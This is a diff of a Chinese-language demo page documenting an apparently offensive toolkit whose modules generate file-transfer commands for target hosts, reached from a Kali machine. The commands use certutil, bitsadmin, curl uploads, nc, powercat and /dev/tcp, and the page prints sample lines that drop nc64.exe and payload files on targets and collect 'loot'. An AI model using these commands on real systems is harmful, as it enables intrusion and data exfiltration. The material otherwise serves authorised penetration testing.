@@ -37,7 +37,7 @@
     </div>
   </div>
 
-  <h2><code>--pic [KEYWORD]</code> — 選一個傳輸方式，只複製 target 指令</h2>
+  <h2><code>--pic|-pc [KEYWORD]</code> — 選一個傳輸方式，只複製 target 指令</h2>
   <div class="demo" data-scene="pic">
     <div class="demo-bar"><button class="replay" type="button">↻ 重播</button></div>
     <div class="panes">
@@ -66,9 +66,9 @@
   <h2>重點</h2>
   <ul class="points">
     <li><b>module 契約</b>：<code>II_MODULE_DIR/NAME.zsh</code>，首行 <code># ii-module: NAME</code>、可選 <code># description:</code>、定義 <code>ii_module_NAME_run()</code>；<code>ii ml [PATTERN]</code> 列出名稱+描述。未知 module / 壞 identity 回 status 2。</li>
-    <li><b>fast-http-cmdgen</b>：upload = 本地 <code>python3 -m http.server</code>（port probe：443,80,8080,8000,8888...）+ 印 target 下載指令；download = 本地 <code>uploadserver</code> + 印 target <code>curl -F "files=@..."</code>。catalog：cmd={certutil,bitsadmin,iwr,wget,curl}、powershell={iwr,curl}、bash={wget,curl}；download 各 shell 只有 curl-multipart 一筆。</li>
-    <li><b>fast-nc-cmdgen catalog</b>（KLTC）：cmd={nc,power}、powershell={nc,powercat}、bash={nc,devtcp,busybox}；TLKC 各 shell={nc,busybox}（power/powercat/devtcp 是 connect-only，不能 listen）。<code>--nc-path</code> 選填：cmd/powershell 預設 <code>nc.exe</code>、bash 預設 <code>nc</code>。</li>
-    <li><b><code>--pic [KEYWORD]</code></b>（兩 module 的 upload/download 都有）：無 keyword + 1 筆→直接複製；無 keyword + &gt;1→fzf 全清單；<code>--pic KW</code> 比中 1→直接複製、&gt;1→fzf <b>KW 命中子集</b>、0→報錯 rc=2。clipboard 只放 target 端指令，複製後<b>仍啟動 Kali backend</b>；clipboard 失敗會把指令印出來（不丟失）。</li>
+    <li><b>fast-http-cmdgen</b>：upload = 本地 <code>python3 -m http.server</code>（port probe：443,80,8080,8000,8888...）+ 印 target 下載指令；download = 本地 <code>uploadserver</code> + 印 target <code>curl -F "files=@..."</code>。payload set（<code>module/fast-http-cmdgen/payloads/&lt;dir&gt;/&lt;os&gt;/&lt;shell&gt;/&lt;method&gt;</code>）：cmd=win/cmd/{certutil,bitsadmin,powershell-iwr,wget,curl}、powershell=win/powershell/{iwr,curl}、bash=lin/bash/{wget,curl}；download 各 shell 只有 curl 一筆。</li>
+    <li><b>fast-nc-cmdgen payload set</b>（<code>&lt;dir&gt;/&lt;mode&gt;/&lt;os&gt;/&lt;shell&gt;/&lt;method&gt;</code>，KLTC）：cmd=win/cmd/{nc,powershell-nc}、powershell=win/powershell/{nc,powercat}、bash=lin/bash/{nc,dev-tcp,busybox}；TLKC 與 shell 無關、放 <code>&lt;os&gt;/any/{nc,busybox}</code>（powershell-nc/powercat/dev-tcp 是 connect-only，不能 listen）。<code>--nc-path</code> 選填：cmd/powershell 預設 <code>nc.exe</code>、bash 預設 <code>nc</code>。</li>
+    <li><b><code>--pic|-pc [KEYWORD]</code></b>（兩 module 的 upload/download 都有）：keyword 對 <b>os/shell/method 路徑 label</b> 做 substring 比對（如 <code>iwr</code> 同時命中 win/powershell/iwr 與 win/cmd/powershell-iwr；<code>powershell-iwr</code>、<code>cmd/nc</code> 可鎖單筆）；無 keyword + 1 筆→直接複製；無 keyword + &gt;1→fzf 全清單；KW 比中 1→直接複製、&gt;1→fzf <b>KW 命中子集</b>、0→報錯 rc=2。clipboard 只放 target 端指令，複製後<b>仍啟動 Kali backend</b>；clipboard 失敗會把指令印出來（不丟失）。</li>
     <li><b><code>--connect</code> = TLKC</b>：target 跑 listen 形式（<code>&lt;nc&gt; -l -p PORT &gt;/&lt; file</code>），Kali 改 dial <code>rhost</code>（要 <code>ii s rhost</code>，不是 lhost）；1 秒 retry loop 等 listener——refused connect 在握手階段就失敗、不會送資料，所以等待安全、無半包風險。port = 明確 <code>--lport</code> 或預設 443（listener 在 target，不做本地 bind probe）。Ctrl-C 隨時中斷。</li>
     <li><b>auto-exit</b>：nc 兩端都用 <code>-q 0</code>（Kali nc v1.10 驗證）——送完 stdin EOF 即退出，不用手動 Ctrl-D；對照印出的 byte count 與 target 檔案大小驗證完整性。</li>
     <li><b>download loot</b>：fast-nc download 收進 <code>$PWD/ii-loot</code>（可 <code>--ldir</code>），同名自動 <code>(N)</code> 遞增改名，與 uploadserver 同方案。</li>
@@ -94,20 +94,20 @@ II_SCENES.http = [
 ];
 
 II_SCENES.pic = [
-  { k: 'cmd', s: 'ii m fast-nc-cmdgen upload --shell cmd --lfile ./www/nc64.exe --pic' },
-  { k: 'note', s: '無 keyword + cmd 有 2 個方法（nc, power）→ fzf 全清單；label 搜尋、preview 看完整指令' },
+  { k: 'cmd', s: 'ii m fast-nc-cmdgen upload --shell cmd --lfile ./www/nc64.exe -pc' },
+  { k: 'note', s: '無 keyword + cmd 有 2 個方法（win/cmd/nc, win/cmd/powershell-nc）→ fzf 全清單；label 搜尋、preview 看完整指令' },
   { k: 'out', s: '<span class="c-purple">ii fast-nc-cmdgen method&gt;</span>' },
-  { k: 'out', s: '  <span class="c-dim">nc</span>       nc.exe 192.0.2.10 443 > %TEMP%\\nc64.exe' },
-  { k: 'out', s: '<span class="c-green">❯ power</span>  powershell.exe -NoProfile -Command "nc.exe 192.0.2.10 443 &gt; %TEMP%\\nc64.exe"' },
-  { k: 'note', s: 'j/k 移動 · Enter 接受 · Esc 取消（rc 1）；--pic nc 這種單命中會直接複製、不開 TUI' },
-  { k: 'out', s: 'copied <span class="c-green">power</span> to clipboard', d: 400 },
+  { k: 'out', s: '  <span class="c-dim">win/cmd/nc</span>             nc.exe 192.0.2.10 443 > %TEMP%\\nc64.exe' },
+  { k: 'out', s: '<span class="c-green">❯ win/cmd/powershell-nc</span>  powershell.exe -NoProfile -Command "nc.exe 192.0.2.10 443 &gt; %TEMP%\\nc64.exe"' },
+  { k: 'note', s: 'j/k 移動 · Enter 接受 · Esc 取消（rc 1）；-pc powershell-nc 這種單命中會直接複製、不開 TUI' },
+  { k: 'out', s: 'copied <span class="c-green">win/cmd/powershell-nc</span> to clipboard', d: 400 },
   { k: 'note', s: 'clipboard 只有 target 端那一條指令；Kali backend 接著照常啟動（sending ... on 0.0.0.0:443）' }
 ];
 
 II_SCENES.tlkc = [
   { k: 'cmd', p: 0, s: 'ii m fast-nc-cmdgen upload --shell bash --lfile ./payload.bin --connect --lport 4567' },
   { k: 'out', p: 0, s: '<span class="c-magenta">[ Bash ]</span>' },
-  { k: 'out', p: 0, s: 'nc -l -p <span class="c-blue">4567</span> > /tmp/payload.bin\nbusybox nc -l -p 4567 > /tmp/payload.bin' },
+  { k: 'out', p: 0, s: 'busybox nc -l -p <span class="c-blue">4567</span> > /tmp/payload.bin\nnc -l -p 4567 > /tmp/payload.bin' },
   { k: 'note', p: 0, s: '--connect = TLKC：target listen、Kali connect；port 預設 443（或 --lport）' },
   { k: 'out', p: 0, s: 'connecting to <span class="c-blue">203.0.113.50:4567</span> (waiting for target listener; Ctrl-C to abort)...' },
   { k: 'note', p: 0, s: 'Kali 進入 standby：每秒 retry 一次；refused connect 在握手階段就失敗，不會送任何資料' },
